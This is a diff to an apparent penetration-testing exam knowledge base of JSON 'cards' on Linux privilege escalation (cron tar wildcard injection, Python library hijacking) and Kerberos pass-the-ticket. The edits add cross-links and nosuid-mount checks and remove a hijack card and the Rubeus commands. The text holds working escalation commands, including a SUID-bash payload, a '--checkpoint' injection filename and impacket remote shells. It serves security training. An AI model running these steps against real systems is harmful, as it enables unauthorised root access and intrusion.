@@ -10581,7 +10581,14 @@
   ],
   "conditional": {
    "when": "you have already found a scheduled job - cron, a systemd timer, or something pspy caught - that runs tar or rsync with a * wildcard inside a directory you can write to"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v3-lpe-5",
+    "title": "Cron wildcard injection — deep exploitation",
+    "why": "the SUID-bash payload and a verification step, for when you cannot hold a listener open — check /tmp is not nosuid first"
+   }
+  ]
  },
  {
   "id": "v3-sa-36b",
@@ -10838,96 +10845,6 @@
     "explanation": "Writable timer files, which let you change the schedule - useful when a daily job would otherwise fall outside your exam window"
    }
   ]
- },
- {
-  "id": "v3-sa-36e",
-  "phase": "Standalone: Linux Privilege Escalation",
-  "title": "Python library hijacking",
-  "description": "If a root script imports a Python module and you can write to a directory in Python's module search path, create a malicious module with the same name.",
-  "commands": [
-   {
-    "cmd": "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
-    "explanation": "The interpreter's module search path, in order. Order is the whole point - a writable directory earlier in the list wins over the real module",
-    "note": "This prints the path for YOUR invocation. A script run by root, by cron, or through sudo can have a different sys.path, and sudo's secure_path and Python's own isolation flags change it, so confirm against how the script is actually executed."
-   },
-   {
-    "cmd": "find / -writable -name '*.py' 2>/dev/null | grep -v proc",
-    "explanation": "Writable Python files anywhere on the box, which is the other way in: edit a module the script already imports rather than shadowing it"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Linux PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
-   },
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "PEASS-ng (LinPEAS/WinPEAS)",
-    "url": "https://github.com/peass-ng/PEASS-ng"
-   },
-   {
-    "label": "GTFOBins",
-    "url": "https://gtfobins.github.io/"
-   }
-  ],
-  "guides": [
-   {
-    "label": "Linux PrivEsc: Python Lib Hijacking",
-    "url": "https://www.hackingarticles.in/linux-privilege-escalation-python-library-hijacking/"
-   }
-  ],
-  "kind": "check",
-  "objective": "Find out whether a privileged Python script imports a module you can supply, by writing to a directory that appears in the interpreter's search path before the real module.",
-  "env": "linux",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "A specific privileged Python script, and knowledge of what it imports",
-    "need": "shell"
-   }
-  ],
-  "expected": "sys.path prints one directory per line, starting with the script's own directory or an empty string for the current directory, then the standard library paths and the site-packages directories. The writable sweep prints .py paths, usually all under your own home directory, and nothing more.",
-  "interpretation": "The mechanism is import resolution order: Python walks sys.path in order and takes the first match, so if any directory listed before the module's real home is writable by you, you own that import. The highest-value entry is the first one, which is the directory containing the script being run - if the privileged script lives somewhere you can write, you do not need the rest of this card. The trap that costs the most time is reading your own sys.path and assuming it applies. The path depends on the interpreter, on the script's location, and on how it was launched: a root cron job, a sudo rule with secure_path, and your interactive shell can all produce different lists. Work out how the script is actually invoked and reason about that path. The second route is simpler and often overlooked - if a module the script already imports is itself writable, you do not need to shadow anything, you just add a line to it. Note also that writing an importable module escalates nothing until the privileged script next runs, so you need either a schedule you can wait out or a sudo rule you can invoke yourself, and that distinction decides whether this is a usable route at all. Finally, the same logic applies to any interpreter with a search path, so a writable entry in Ruby's load path or PHP's include path is the same finding in a different language.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A writable directory ahead of the real module in the relevant search path, or a writable module the script already imports - plant the code and trigger the script"
-   },
-   {
-    "set": "done_none",
-    "when": "The search path holds nothing writable and no imported module is writable - COMPLETE, this route is closed"
-   },
-   {
-    "set": "review",
-    "when": "You only checked your own sys.path, or you cannot tell how the privileged script is launched - resolve that before clearing it"
-   },
-   {
-    "set": "blocked",
-    "when": "You can plant the module but have no way to make the privileged script run - record it and look for a trigger elsewhere"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "echo 'import os; os.system(\"chmod +s /bin/bash\")' > /writable/path/module_name.py",
-    "explanation": "Place the hijacking module. It must be named exactly as the script imports it, and it runs on import - this payload makes bash SUID so you can then run /bin/bash -p",
-    "note": "/writable/path and module_name are placeholders - substitute the directory that actually appears in the path and the exact module name the script imports. Setting the SUID bit on /bin/bash is loud and persistent, so take your shell and note what you changed."
-   },
-   {
-    "cmd": "ls -la /usr/lib/python3*/",
-    "explanation": "Permissions on the system library directories, to see whether the real module locations are writable at all"
-   }
-  ],
-  "conditional": {
-   "when": "you have already found a Python script that runs as another user - from sudo -l, a cron job, a systemd timer or pspy. Without such a script there is nothing here to hijack"
-  }
  },
  {
   "id": "v3-sa-36f",
@@ -11448,7 +11365,7 @@
    {
     "cmd": "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /writeable/dir/shell.sh && chmod +x /writeable/dir/shell.sh",
     "explanation": "The payload, created first. This one makes a SUID copy of bash in /tmp, which is quieter than a reverse shell and does not need a listener held open",
-    "note": "/writeable/dir is a placeholder for the directory the wildcard actually covers. A SUID root bash in /tmp is obvious and persistent - note that you created it, and take your shell promptly."
+    "note": "/writeable/dir is a placeholder for the directory the wildcard actually covers. Check the mount first: mount | grep ' /tmp ' — if /tmp is nosuid the SUID bit is set but ignored, so ls still shows -rwsr-xr-x and the watch below reads as success while /tmp/rootbash -p gives you nothing. Write the copy somewhere else, or use the reverse-shell payload in 'Wildcard injection (cron + tar/rsync)', which does not depend on the mount. A SUID root bash is also obvious and persistent — note that you created it, and take your shell promptly."
    },
    {
     "cmd": "echo '' > '/writeable/dir/--checkpoint=1'",
@@ -11463,7 +11380,7 @@
    {
     "cmd": "watch -n 5 'ls -la /tmp/rootbash 2>/dev/null'",
     "explanation": "Verify rather than guess: poll for the SUID bash the payload creates. When it appears, run /tmp/rootbash -p",
-    "note": "Press Ctrl-C to stop watching. If nothing appears after the schedule has clearly passed, the problem is a precondition, not patience."
+    "note": "Press Ctrl-C to stop watching. The file appearing is not proof on its own — run /tmp/rootbash -p and check id for euid=0, because a nosuid mount produces a file that looks right and does nothing. If nothing appears at all after the schedule has clearly passed, the problem is a precondition, not patience."
    }
   ],
   "links": [
@@ -11537,7 +11454,14 @@
   ],
   "conditional": {
    "when": "you have confirmed a scheduled job that runs tar, rsync or a similar tool with a * wildcard in a directory you can write to - from /etc/crontab, a systemd timer, or pspy"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v3-sa-36a",
+    "title": "Wildcard injection (cron + tar/rsync)",
+    "why": "the reverse-shell payload, which is mount-independent, plus the rsync form and the /var/backups/* vs /var/backups precondition"
+   }
+  ]
  },
  {
   "id": "v3-lpe-6",
@@ -11549,6 +11473,11 @@
     "cmd": "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
     "explanation": "The module search path in resolution order. A writable directory appearing before the real module's location is the finding",
     "note": "This is the path for YOUR invocation. The script's own directory comes first, and a root cron job or a sudo rule with secure_path can produce a different list, so reason about how the script is actually launched."
+   },
+   {
+    "cmd": "find / -writable -name '*.py' 2>/dev/null | grep -v proc",
+    "explanation": "Writable Python files anywhere on the box, which is the other way in: edit a module the script already imports rather than shadowing it",
+    "note": "Faster and more targeted than the root-owned sweep above when you already know the script: the writable module it imports is the easier of the two routes, because you append a line instead of shadowing anything. Excludes /proc, which otherwise floods the output."
    },
    {
     "cmd": "find / -name '*.py' -user root -exec grep -l 'import' {} \\; 2>/dev/null | head -20",
@@ -11598,8 +11527,8 @@
     "text": "A way to make that script run - a schedule you can wait for, or a sudo rule you can invoke"
    }
   ],
-  "expected": "sys.path prints one directory per line: the script's directory or an empty string first, then the standard library paths, then site-packages. The find prints paths to root-owned .py files. Ruby's load path prints similarly. The library listing shows root-owned, non-writable directories on a normal install.",
-  "interpretation": "Import resolution takes the first match along the search path, so the question is only ever whether anything writable by you comes before the real module. The first entry carries the most weight because it is the directory holding the script being executed - if the privileged script lives somewhere you can write, you are done without touching the rest. The second route is easier still and often missed: if a module the script already imports is itself writable, you do not need to shadow anything, you add a line. What wastes time is reading your own sys.path and assuming it applies to root's invocation. The path depends on the interpreter binary, the script's location and how it was launched, and sudo's secure_path and Python's isolation flags change it, so work out the real invocation before concluding anything. Keep the trigger in mind as a precondition rather than an afterthought: planting a module escalates nothing until the privileged script runs again, so if the only trigger is a weekly timer, this is not a route you can use today. The same mechanism applies to Ruby's load path and to any interpreter with a search order, so if the privileged script is Ruby, read that path with the same eye. Verify afterwards by its side effect - check for the SUID bash, or whatever your payload does - rather than assuming the import happened.",
+  "expected": "sys.path prints one directory per line: the script's directory or an empty string first, then the standard library paths, then site-packages. The find prints paths to root-owned .py files, and the writable sweep prints .py paths you can edit — usually only ones under your own home directory. Ruby's load path prints similarly. The library listing shows root-owned, non-writable directories on a normal install.",
+  "interpretation": "Import resolution takes the first match along the search path, so the question is only ever whether anything writable by you comes before the real module. The first entry carries the most weight because it is the directory holding the script being executed - if the privileged script lives somewhere you can write, you are done without touching the rest. The second route is easier still and often missed: if a module the script already imports is itself writable, you do not need to shadow anything, you add a line. What wastes time is reading your own sys.path and assuming it applies to root's invocation. The path depends on the interpreter binary, the script's location and how it was launched, and sudo's secure_path and Python's isolation flags change it, so work out the real invocation before concluding anything. Keep the trigger in mind as a precondition rather than an afterthought: planting a module escalates nothing until the privileged script runs again, so if the only trigger is a weekly timer, this is not a route you can use today. The same mechanism applies to Ruby's load path and to any interpreter with a search order, so if the privileged script is Ruby read that path with the same eye, and a writable entry in PHP's include path is the same finding again. Verify afterwards by its side effect - check for the SUID bash, or whatever your payload does - rather than assuming the import happened.",
   "decision": [
    {
     "set": "done_find",
@@ -18976,10 +18905,6 @@
     "url": "https://github.com/fortra/impacket"
    },
    {
-    "label": "Rubeus",
-    "url": "https://github.com/GhostPack/Rubeus"
-   },
-   {
     "label": "PKINITtools",
     "url": "https://github.com/dirkjanm/PKINITtools"
    }
@@ -19007,7 +18932,7 @@
     "need": "domain"
    }
   ],
-  "expected": "getTGT prints 'Saving ticket in user.ccache'. psexec or wmiexec with -k -no-pass authenticates with no credential prompt and returns a shell as the user. Rubeus prints the base64 ticket and 'Ticket successfully imported!'.",
+  "expected": "getTGT prints 'Saving ticket in user.ccache'. psexec or wmiexec with -k -no-pass authenticates with no credential prompt and returns a shell as the user.",
   "interpretation": "The practical reason to do this on an exam is not stealth, it is that some things only work over Kerberos: constrained delegation, S4U, and hosts configured to refuse NTLM. If NTLM pass-the-hash already gets you where you want to be, this card is a detour. Kerberos is stricter than NTLM in three specific ways, and all three show up here. It authenticates to names, so psexec must be given the FQDN and that name must resolve to the right host — an IP produces a principal-unknown error no matter how good your ticket is. It is time-sensitive, so a clock more than five minutes from the DC yields KRB_AP_ERR_SKEW. And it depends on the environment variable: if KRB5CCNAME names a file that does not exist, the tools quietly fall back to password authentication and then fail because you passed -no-pass, which reads like a credential problem and is not. Note what the ticket is and is not. A TGT acts for that user everywhere the user has rights, so it is not an escalation on its own — a low-privileged user's TGT buys you a low-privileged shell. The ticket also carries the group memberships that existed when it was issued, so if you have just changed a group membership you need a fresh TGT for it to count. Tickets expire, typically after ten hours, so a chain that worked earlier in the day may need getTGT re-run rather than debugging.",
   "decision": [
    {
@@ -19032,11 +18957,6 @@
     "cmd": "impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
     "explanation": "WMI instead of psexec, over the same ticket. Leaves no service behind on the target and often succeeds where psexec is blocked",
     "note": "Gives a semi-interactive shell rather than a full one."
-   },
-   {
-    "cmd": "Rubeus.exe asktgt /user:user /rc4:NTLM_HASH /ptt",
-    "explanation": "[WIN] From a Windows host: Rubeus requests the TGT from the hash and injects it straight into your logon session, so native tools use it with no ccache file",
-    "note": "Needs Rubeus.exe on the target and will be flagged by Defender. /rc4: takes the NT hash."
    }
   ],
   "conditional": {
